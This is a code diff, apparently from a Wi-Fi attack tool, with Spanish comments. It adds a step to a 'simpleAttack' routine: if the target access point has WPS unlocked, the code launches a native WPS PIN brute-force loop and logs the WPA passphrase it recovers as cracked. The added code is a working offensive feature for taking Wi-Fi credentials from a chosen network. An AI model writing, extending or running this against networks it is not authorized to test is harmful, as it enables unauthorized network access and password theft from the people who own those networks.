@@ -4901,6 +4901,34 @@ window.simpleAttack = async function () {
       }
       if (!(await window.checkPmfGate(bssid, ch))) { window._simpleStop = true; return; }
       syncTargetEverywhere(bssid, ssid, ch);
+
+      // E0-46: si el objetivo tiene WPS activo, lanzar bucle PIN por mitades nativo (AIC8800D80)
+      // antes de capturar/handshake. Éxito solo con PSK real de M8.
+      const wpsActive = n && (n.wps_config_methods != null || n.wps_state != null) && !n.wps_locked;
+      if (bssid && ssid && ch && wpsActive) {
+        // Convertir canal a MHz para el parámetro freq
+        const freqMhz = window.channelToFreqMhz(ch) || 2437;
+        log(`[WPS] Objetivo con WPS activo (config_methods=${n.wps_config_methods}, state=${n.wps_state}) → lanzando bucle PIN nativo…`, 'warn');
+        try {
+          const r = await window.__invoke('aic_wps_pin_loop', { bssid, freq: freqMhz, ssid, startP1: 0, startP2: 0 });
+          if (r && r.success && r.credential && r.credential.psk) {
+            log(`✅ WPS NATIVO: PSK recuperada de M8: ${r.credential.psk}`, 'ok');
+            cracked = true;
+            hashFile = null; // WPS nativo no produce .22000 directo; la PSK ya está en r.credential.psk
+            // Si el usuario quiere crackear, puede pulsar Atacar con el hash manual
+          } else if (r && r.cancelled) {
+            log('⏹ Bucle WPS cancelado por el usuario.', 'warn');
+          } else if (r && r.setup_locked) {
+            log('❌ WPS bloqueado por el AP (SETUP_LOCKED).', 'error');
+          } else if (!r || !r.associated) {
+            log('⚠️ Asociación 802.11 NO completada: sin enlace no hay bucle PIN (bloqueo D-04).', 'warn');
+          } else {
+            log('⚠️ Bucle WPS terminó sin PSK real: ' + (r?.message || 'desconocido'), 'warn');
+          }
+        } catch (e) {
+          log('[WPS] Error invocando bucle PIN nativo: ' + e, 'error');
+        }
+      }
     } else {
       ssid = valOrEmpty($('ultra-ssid')?.value) || '';
       bssid = valOrEmpty($('ultra-bssid')?.value) || '';
